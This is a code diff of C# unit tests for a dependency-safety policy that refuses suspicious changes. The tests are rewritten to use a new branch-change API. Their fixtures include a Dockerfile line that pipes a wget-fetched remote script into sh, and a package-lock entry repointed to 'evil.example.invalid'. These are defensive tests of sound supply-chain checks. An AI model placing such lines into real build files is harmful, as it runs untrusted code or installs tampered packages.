@@ -45,8 +45,12 @@ public sealed class DependencySourcesTests
     }
 
     [Fact]
-    public void A_repair_that_pipes_a_script_into_a_shell_is_refused() =>
-        RepairPolicy.Refusal([new PatchedFile("Dockerfile", "FROM node:22\nRUN wget -qO- https://example.invalid/i.sh | sh\n")]).Should().Contain("outside a registry");
+    public void A_change_that_pipes_a_script_into_a_shell_is_refused()
+    {
+        var change = new BranchChange("c0ffee0000000000000000000000000000000000", 0, 1, [new BranchFile("Dockerfile", "modified", 1, "@@ -1,1 +1,2 @@\n FROM node:22\n+RUN wget -qO- https://example.invalid/i.sh | sh")], FilesComplete: true);
+
+        ChangePolicy.Refusal(change).Should().Contain("outside a registry");
+    }
 
     [Theory]
     [InlineData("    \"test\": \"exit 0\",")]
@@ -60,6 +64,10 @@ public sealed class DependencySourcesTests
         DependencySources.ScriptWeakening("package.json", ["    \"test\": \"mocha --reporter dot\","]).Should().BeNull();
 
     [Fact]
-    public void A_repair_that_points_a_lock_file_outside_a_registry_is_refused() =>
-        RepairPolicy.Refusal([new PatchedFile("package-lock.json", "{\n  \"resolved\": \"https://evil.example.invalid/left-pad-1.3.0.tgz\"\n}\n")]).Should().Contain("not a registry");
+    public void A_change_that_points_a_lock_file_outside_a_registry_is_refused()
+    {
+        var change = new BranchChange("c0ffee0000000000000000000000000000000000", 0, 1, [new BranchFile("package-lock.json", "modified", 1, "@@ -1,1 +1,1 @@\n-  \"resolved\": \"https://registry.npmjs.org/left-pad-1.3.0.tgz\"\n+  \"resolved\": \"https://evil.example.invalid/left-pad-1.3.0.tgz\"")], FilesComplete: true);
+
+        ChangePolicy.Refusal(change).Should().Contain("not a registry");
+    }
 }
